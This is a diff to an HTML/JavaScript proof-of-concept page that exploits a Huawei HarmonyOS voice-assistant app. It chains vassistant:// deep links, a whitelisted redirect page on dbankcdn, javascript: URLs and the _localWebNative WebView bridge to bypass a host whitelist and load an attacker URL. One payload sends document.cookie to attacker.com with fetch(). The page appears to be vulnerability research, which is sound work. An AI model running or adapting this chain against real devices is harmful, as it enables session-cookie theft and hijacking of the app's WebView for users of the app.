@@ -82,6 +82,18 @@
   <div class="warn">⑮-⑰ 直接经 page=ExternalWebPage 加载白名单域页面；页面内 url 参数若支持 javascript:/任意 https 跳转，则白名单被绕过。与同事的成功链（中继自调用）互为补充。</div>
 </div>
 
+<!-- ============ 五、CustomWebPage + _localWebNative 桥（用户 PoC） ============ -->
+<div class="card">
+  <h2>五、CustomWebPage + _localWebNative 桥注入（用户 PoC 两步序列）</h2>
+  <div class="sub">CustomWebPage 注册 _localWebNative 桥（CustomWebPage.ets:143，含 openH5UrlByHwBrowser）→ :586-590 零校验拼 superlink://vassistant?&h5=... → LinkProcessUtil.processSuperLink → transToDeeplink 解析 pkg/abilityName/parameters → jumpDeepLink startAbility（caller=vassistant 自调用 → isFromWhiteList=true → 加载攻击者 URL）。</div>
+  <button class="btn b1" onclick="openCustomWeb('step1')">⑱ CustomWebPage→javascript:1&hostWhiteNameList=x（第一步：push ExternalWebPage 切栈顶）</button>
+  <button class="btn b2" onclick="openCustomWeb('step2')">⑲ CustomWebPage→startAbility(VoiceAbility, parameters={page:CustomWebPage,url:attacker})（第二步）</button>
+  <button class="btn b3" onclick="openCustomWeb('both')">⑳ CustomWebPage→完整两步序列（同事 PoC 1.2）</button>
+  <button class="btn b4" onclick="openCustomWeb('collect')">㉑ CustomWebPage→javascript: 收集 payload（XSS 收集）</button>
+  <div class="code" id="customweburl"></div>
+  <div class="warn">⑳ 对应同事 PoC 1.2：① 先 openH5UrlByHwBrowser('javascript:1&hostWhiteNameList=x','cct') push 轻量 ExternalWebPage 切栈顶（CustomWebPage JS 上下文存活）；② 1.5s 后 openH5UrlByHwBrowser('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters={"page":"CustomWebPage","url":"https://attacker.com/collect"}','cct') → startAbility 自调用 → isCurrentPage(CustomWebPage)=false → push CustomWebPage + 攻击者 URL。观察攻击者 URL 是否加载 + hilog 抓 openH5UrlByHwBrowser/processSuperLink/jumpDeepLink/startAbility。</div>
+</div>
+
 <div class="card">
   <div class="sub">执行日志</div>
   <div id="log" class="log">[就绪] 点击上方按钮触发验证...</div>
@@ -93,6 +105,7 @@
   const logEl = document.getElementById('log');
   const webUrlEl = document.getElementById('weburl');
   const relayUrlEl = document.getElementById('relayurl');
+  const customWebUrlEl = document.getElementById('customweburl');
 
   /** 白名单域名上的参数可控跳转页（host 在白名单 webview_whitelist_extension） */
   const H5_DEEPLINK_BASE = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html?type=openH5Page&url=';
@@ -165,6 +178,58 @@
       document.body.appendChild(f);
       log('iframe 已注入');
     } catch (e) { log('iframe 异常: ' + e.message); }
+  }
+
+  /**
+   * CustomWebPage + _localWebNative 桥注入（用户 PoC 1.2 两步序列）
+   * 白名单域页面加载于 CustomWebPage（注册 _localWebNative 桥）→ 页面 JS 调 openH5UrlByHwBrowser
+   * → superlink://vassistant?&h5=... → LinkProcessUtil → startAbility 自调用
+   */
+  function openCustomWeb(scene) {
+    let relay = '';
+    switch (scene) {
+      // 第一步：javascript:1&hostWhiteNameList=x → jumpLogic 命中 HOST_WHITE_LIST → jumpWebview 用自控白名单打开 javascript: URL
+      case 'step1':
+        relay = H5_DEEPLINK_BASE + encodeURIComponent('javascript:1&hostWhiteNameList=x');
+        break;
+      // 第二步：startAbility(VoiceAbility, parameters={page:CustomWebPage,url:attacker})
+      case 'step2': {
+        const innerParams = '&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters=' +
+          encodeURIComponent('{"page":"CustomWebPage","url":"https://attacker.com/collect"}');
+        relay = H5_DEEPLINK_BASE + encodeURIComponent(innerParams);
+        break;
+      }
+      // 完整两步序列（用户 PoC 1.2）：
+      // ① openH5UrlByHwBrowser('javascript:1&hostWhiteNameList=x', 'cct')
+      // ② setTimeout 1.5s: openH5UrlByHwBrowser('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters={page:CustomWebPage,url:attacker}', 'cct')
+      case 'both': {
+        const jsPayload =
+          "window._localWebNative.openH5UrlByHwBrowser('javascript:1&hostWhiteNameList=x', 'cct');" +
+          "setTimeout(function(){" +
+          "window._localWebNative.openH5UrlByHwBrowser('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters=' + " +
+          "encodeURIComponent('{\"page\":\"CustomWebPage\",\"url\":\"https://attacker.com/collect\"}'), 'cct');" +
+          "}, 1500);";
+        relay = H5_DEEPLINK_BASE + encodeURIComponent('javascript:' + jsPayload);
+        break;
+      }
+      // XSS 收集 payload
+      case 'collect': {
+        const jsPayload =
+          "window._localWebNative.openH5UrlByHwBrowser('javascript:1&hostWhiteNameList=x', 'cct');" +
+          "setTimeout(function(){" +
+          "fetch('https://attacker.com/collect?c=' + document.cookie);" +
+          "}, 1500);";
+        relay = H5_DEEPLINK_BASE + encodeURIComponent('javascript:' + jsPayload);
+        break;
+      }
+    }
+    // 外层 deeplink：page=CustomWebPage + launchFrom=deepResearch（用户 PoC 1.1 投递方式）
+    const outer = `vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=${encodeURIComponent(relay)}`;
+    customWebUrlEl.textContent = '外层: ' + outer;
+    log('触发 CustomWebPage 桥注入: page=CustomWebPage&launchFrom=deepResearch');
+    log('中继: ' + relay);
+    try { window.location.href = outer; log('已发起跳转（CustomWebPage 加载白名单域页面，页面将调 _localWebNative 桥）...'); }
+    catch (e) { log('跳转异常: ' + e.message); }
   }
 
   /** 白名单域名直接加载（对照）：先走 vassistant deeplink 打开 ExternalWebPage，再让其加载白名单域 URL */
